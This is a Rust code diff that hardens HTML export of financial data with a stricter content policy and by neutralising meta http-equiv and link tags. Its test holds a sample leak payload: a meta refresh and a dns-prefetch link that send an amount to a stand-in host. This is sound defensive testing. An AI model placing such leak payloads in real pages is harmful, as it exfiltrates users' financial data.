@@ -262,6 +262,22 @@ fn csv(rows: Vec<Vec<Value>>) -> Vec<u8> {
     out.into_bytes()
 }
 
+/// The start of an exported page that can hold amounts.
+const GUARD: &str = "<meta http-equiv=\"Content-Security-Policy\" content=\"default-src 'none'; style-src 'unsafe-inline'; img-src data:; font-src data:; form-action 'none'; base-uri 'none'\">\n\
+    <meta http-equiv=\"x-dns-prefetch-control\" content=\"off\">\n";
+
+/// `what` in lower case, without other characters than ASCII.
+fn replace_any_case(text: &str, what: &str, with: &str) -> String {
+    let lower = text.to_ascii_lowercase();
+    let (mut out, mut done) = (String::with_capacity(text.len()), 0);
+    for (at, _) in lower.match_indices(what) {
+        out.push_str(&text[done..at]);
+        out.push_str(with);
+        done = at + what.len();
+    }
+    out + &text[done..]
+}
+
 /// The ending of the file name, and the bytes.
 pub fn export(
     kind: &str,
@@ -274,14 +290,16 @@ pub fn export(
     Ok(match kind {
         "text" => ("md", text.into()),
         "html" => {
-            // Opened in a browser it must not run either, if it can hold amounts.
-            let guard = match has_finance {
+            // Opened in a browser it must not run or send anything either, if it can hold amounts.
+            let page = match has_finance {
+                // The policy stops neither `<meta http-equiv=refresh>` nor `<link rel=dns-prefetch>`.
                 true => {
-                    "<meta http-equiv=\"Content-Security-Policy\" content=\"default-src 'none'; style-src 'unsafe-inline'; img-src data:; font-src data:\">\n"
+                    let text = replace_any_case(text, "http-equiv", "data-removed");
+                    format!("{GUARD}{}", replace_any_case(&text, "<link", "<x-link"))
                 }
-                false => "",
+                false => text.to_string(),
             };
-            ("html", format!("{guard}{text}").into_bytes())
+            ("html", page.into_bytes())
         }
         "table" => {
             let columns = list(&content["columns"]);
@@ -742,6 +760,17 @@ mod tests {
                 .unwrap()
                 .contains("default-src 'none'")
         );
+        // Neither may send an amount out when the saved page is opened.
+        let leaks = "<META HTTP-EQUIV=refresh content='0;url=https://a.example/?500'>\
+                     <LiNk rel=dns-prefetch href=//500.a.example><p>\u{130}ok";
+        let page = export("html", &json!(leaks), true).unwrap().1;
+        let page = String::from_utf8(page).unwrap();
+        let own = page.strip_prefix(GUARD).unwrap().to_lowercase();
+        assert!(
+            !own.contains("http-equiv") && !own.contains("<link"),
+            "{own}"
+        );
+        assert!(page.contains("form-action 'none'") && page.ends_with("<p>\u{130}ok"));
     }
 
     #[test]
